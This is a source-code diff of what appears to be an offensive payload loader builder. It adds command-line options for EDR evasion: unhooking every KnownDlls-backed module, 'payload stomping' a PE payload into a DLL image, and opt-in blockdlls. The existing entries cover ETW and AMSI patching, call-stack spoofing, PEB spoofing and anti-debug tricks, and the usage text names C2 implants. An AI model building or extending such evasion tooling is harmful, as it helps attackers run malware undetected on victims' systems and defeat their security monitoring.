@@ -90,7 +90,7 @@ static const DISABLE_ENTRY kDisableMap[] = {
     /* OPSEC technique disable */
     { "etw",       OPSEC_FLAG_NO_ETW,           DGROUP_OPSEC,   "EtwEventWrite patch (ETW telemetry)" },
     { "amsi",      OPSEC_FLAG_NO_AMSI,          DGROUP_OPSEC,   "AmsiScanBuffer patch (only when amsi.dll already loaded)" },
-    { "blockdlls", OPSEC_FLAG_NO_BLOCKDLLS,     DGROUP_OPSEC,   "ProcessSignaturePolicy MicrosoftSignedOnly (block 3rd-party DLL loads)" },
+    { "blockdlls", OPSEC_FLAG_NO_BLOCKDLLS,     DGROUP_OPSEC,   "Keep blockdlls off (default; --blockdlls opts in)" },
     { "spoofing",  OPSEC_FLAG_NO_CALLSTACK,     DGROUP_OPSEC,   "Call-stack spoofing (SilentMoonwalk RSP pivot)" },
     { "peb",       OPSEC_FLAG_NO_PEB,           DGROUP_OPSEC,   "PEB path/cmdline spoof" },
     { "tls",       OPSEC_FLAG_NO_TLS,           DGROUP_OPSEC,   "TLS anti-debug callback" },
@@ -202,7 +202,7 @@ static void BuildConfig_Defaults(BUILD_CONFIG* cfg) {
     cfg->sleepFwdMs       = 0;
     cfg->uptimeMin        = 0;
     cfg->hammerMs         = 0;
-    cfg->opsecFlags       = 0;
+    cfg->opsecFlags       = OPSEC_FLAG_NO_BLOCKDLLS;   /* blockdlls is opt-in */
     cfg->pfxPath          = NULL;
     cfg->pfxPass          = NULL;
     cfg->tsUrl            = NULL;
@@ -294,6 +294,15 @@ static BOOL ParseArgs(int argc, char* argv[], BUILD_CONFIG* cfg) {
         else if (_stricmp(argv[i], "--unhook") == 0) {
             cfg->opsecFlags |= OPSEC_FLAG_UNHOOK;
         }
+        else if (_stricmp(argv[i], "--unhook-all") == 0) {
+            cfg->opsecFlags |= OPSEC_FLAG_UNHOOK | OPSEC_FLAG_UNHOOK_ALL;
+        }
+        else if (_stricmp(argv[i], "--payload-stomp") == 0) {
+            cfg->opsecFlags |= OPSEC_FLAG_PAYLOAD_STOMP;
+        }
+        else if (_stricmp(argv[i], "--blockdlls") == 0) {
+            cfg->opsecFlags &= ~OPSEC_FLAG_NO_BLOCKDLLS;
+        }
         else if (_stricmp(argv[i], "--show-console") == 0) {
             cfg->opsecFlags |= OPSEC_FLAG_SHOW_CONSOLE;
         }
@@ -361,6 +370,12 @@ static void PrintUsage(void) {
     printf("                             (required for C2 implants that spawn their own threads)\n");
     printf("  --unhook                   Restore original .text bytes in ntdll/kernel32/kernelbase\n");
     printf("                             from \\KnownDlls\\ clean copies, overwriting EDR inline hooks\n");
+    printf("  --unhook-all               --unhook plus every other KnownDlls-backed module [opt-in]\n");
+    printf("                             (.rdata/EAT hooks and hardware breakpoints still remain)\n");
+    printf("  --payload-stomp            Run the PE payload from a pool DLL image (MEM_IMAGE,\n");
+    printf("                             disk-backed) instead of a private RX allocation [opt-in]\n");
+    printf("  --blockdlls                Enable ProcessSignaturePolicy MicrosoftSignedOnly\n");
+    printf("                             (blocks unsigned DLL loads; detectable) [opt-in]\n");
     printf("  --show-console             Show the CUI payload's console window and rebind\n");
     printf("                             stdin/stdout/stderr to it (interactive payloads)\n");
     printf("\n");
